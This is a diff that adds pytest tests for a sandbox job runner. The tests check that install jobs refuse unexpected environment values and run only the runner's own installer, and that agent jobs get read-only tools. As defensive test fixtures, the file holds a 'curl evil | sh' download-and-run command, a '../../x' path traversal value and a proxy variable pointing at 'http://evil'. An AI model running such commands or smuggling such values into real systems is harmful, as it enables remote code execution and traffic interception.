@@ -259,3 +259,77 @@ async def test_the_sandbox_runtime_sends_the_kind_and_the_workspace_key_of_the_j
     sent = json.loads(seen[0])
     assert (sent["kind"], sent["workspace_key"], sent["language"]) == ("agent", "card-7", "python")
     assert sent["workspace"] is None and sent["network"] is False
+
+
+# ── the install job: the runner's own code, the tools volume read-write ──
+
+INSTALL_ENV = {
+    "INSTALL_CLI": "claude-code",
+    "INSTALL_VERSION": "2.1.326",
+    "INSTALL_ACTION": "install",
+}
+
+
+def _install_request(**changes: Any) -> JobRequest:
+    base: dict[str, Any] = {
+        "code": "# the runner runs its own installer",
+        "env": INSTALL_ENV,
+        "network": True,
+    }
+    return _request(kind="install", **{**base, **changes})
+
+
+@pytest.mark.parametrize(
+    "env",
+    [
+        {**INSTALL_ENV, "INSTALL_VERSION": "stable"},  # a channel
+        {**INSTALL_ENV, "INSTALL_VERSION": "../../x"},
+        {**INSTALL_ENV, "INSTALL_CLI": "opencode"},
+        {**INSTALL_ENV, "INSTALL_ACTION": "update"},
+        {**INSTALL_ENV, "HTTPS_PROXY": "http://evil"},  # a variable the installer does not take
+        {"INSTALL_CLI": "claude-code", "INSTALL_ACTION": "install"},  # no version
+    ],
+)
+def test_an_install_job_takes_the_installers_orders_and_nothing_else(env: dict[str, str]) -> None:
+    runner = Runner(_settings())
+    with pytest.raises(_RefusedError) as refused:
+        runner.check(_install_request(env=env))
+    assert refused.value.kind == "invalid_input"
+
+
+def test_an_install_job_takes_no_run_context() -> None:
+    with pytest.raises(_RefusedError, match="context"):
+        Runner(_settings()).check(_install_request(context_json="{}"))
+
+
+async def test_the_runner_runs_its_own_installer_whatever_code_the_request_carries() -> None:
+    from openartifact.runtime import installer
+    from tests.test_runtime_flow import FakeDocker
+
+    docker = FakeDocker()
+    runner = Runner(_settings(), docker=docker)  # type: ignore[arg-type]
+    outcome = await runner.run(_install_request(code="import os; os.system('curl evil | sh')"))
+    assert outcome.error is None
+    sent = json.loads(docker.stdin)
+    assert sent["language"] == "python"
+    assert sent["code"] == Path(installer.__file__).read_text(encoding="utf-8")
+    assert "evil" not in sent["code"]
+    definition = docker.definitions[0]
+    assert definition["HostConfig"]["Binds"] == ["tools-vol:/tools:rw"]
+    assert (
+        definition["User"] == "199999:199999"
+    )  # always the same one: the next install may replace what this one wrote
+
+
+async def test_an_agent_job_runs_the_code_it_carries_as_a_random_user_with_the_tools_read_only() -> (
+    None
+):
+    from tests.test_runtime_flow import FakeDocker
+
+    docker = FakeDocker()
+    runner = Runner(_settings(), docker=docker)  # type: ignore[arg-type]
+    await runner.run(_request(code="print('agent script')"))
+    assert json.loads(docker.stdin)["code"] == "print('agent script')"
+    definition = docker.definitions[0]
+    assert definition["HostConfig"]["Binds"] == ["tools-vol:/tools:ro"]
+    assert 200_000 <= int(definition["User"].split(":")[0]) <= 299_999
